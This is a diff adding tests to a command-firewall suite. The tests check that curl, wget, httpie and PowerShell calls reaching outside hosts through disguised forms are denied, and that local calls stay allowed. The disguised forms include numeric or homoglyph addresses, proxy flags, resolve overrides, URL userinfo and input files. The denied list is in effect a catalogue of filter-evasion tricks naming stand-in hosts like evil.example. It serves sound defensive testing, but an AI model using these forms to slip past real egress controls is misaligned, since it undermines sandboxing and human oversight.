@@ -129,4 +129,67 @@ describe("relay-firewall", () => {
       expect(checkCommand(cmd, { workspace: ws }), cmd).toEqual({ allow: true });
     }
   });
+
+  it("curl and wget addresses in unusual forms are denied", () => {
+    const denied: [cmd: string, dialect?: "powershell"][] = [
+      ["curl bun.sh"],
+      ["curl -fsSL bun.sh"],
+      ["curl install.zip"],
+      ["curl notes.md"],
+      ["wget get.evil.sh"],
+      ["iwr evil.md", "powershell"],
+      ["curl 16843009"],
+      ["curl 0x01010101"],
+      ["curl //evil.example"],
+      ["curl http:/evil.example"],
+      ["curl {evil,x}.example"],
+      ["curl [::ffff:1.1.1.1]"],
+      ["curl \u0435vil.example"],
+      ["curl --connect-to ::evil.example: http://localhost"],
+      ["curl --resolve localhost:80:1.1.1.1 http://localhost"],
+      ["wget -i urls.txt"],
+      ["wget --input-file=urls.txt"],
+      ["curl -x evil.example:3128 http://localhost"],
+      ["curl --proxy evil.example http://localhost"],
+      ["curl --socks5 evil.example http://localhost"],
+      ["curl --preproxy evil.example http://localhost"],
+      ["curl --url evil.example"],
+      ["curl -sSo out.txt evil.example"],
+      ["http evil.sh"],
+      ["http POST evil.sh a=b"],
+      ["xh get evil.sh"],
+      ["https evil.sh"],
+      ['curl "$URL"'],
+      ["curl http://localhost@evil.example"],
+      ["curl localhost evil.sh"],
+      ["curl -K hosts.txt"],
+    ];
+    for (const [cmd, dialect] of denied) {
+      expect(commandRisk(cmd, ws, [], dialect), cmd).not.toBeNull();
+    }
+  });
+
+  it("harmless local calls stay allowed", () => {
+    const allowed: [cmd: string, dialect?: "powershell"][] = [
+      ["curl -sSo a.b.c localhost:8787"],
+      ["curl --connect-timeout 1.5 http://localhost"],
+      ["curl --max-filesize 1.5 localhost"],
+      ["curl --cacert ca.pem https://localhost"],
+      ["wget -qO- localhost:8787"],
+      ["curl [::1]:8787"],
+      ["curl -s -o /dev/null -w '%{time_total}' localhost:8787"],
+      [`curl -X POST -H 'Content-Type: application/json' -d '{"a":1}' http://127.0.0.1:3000/api?x=1`],
+      ["curl --resolve app.local:80:127.0.0.1 http://localhost"],
+      ["curl --connect-to localhost:80:127.0.0.1:8080 http://localhost"],
+      ["http localhost:3000/x a=b"],
+      ["http POST localhost:3000 a=b X-Test:1"],
+      ["http :3000/health"],
+      ["iwr http://localhost:3000 -OutFile notes.md", "powershell"],
+      ["curl http://localhost:3000/$id"],
+      ["curl --version"],
+    ];
+    for (const [cmd, dialect] of allowed) {
+      expect(commandRisk(cmd, ws, [], dialect), cmd).toBeNull();
+    }
+  });
 });
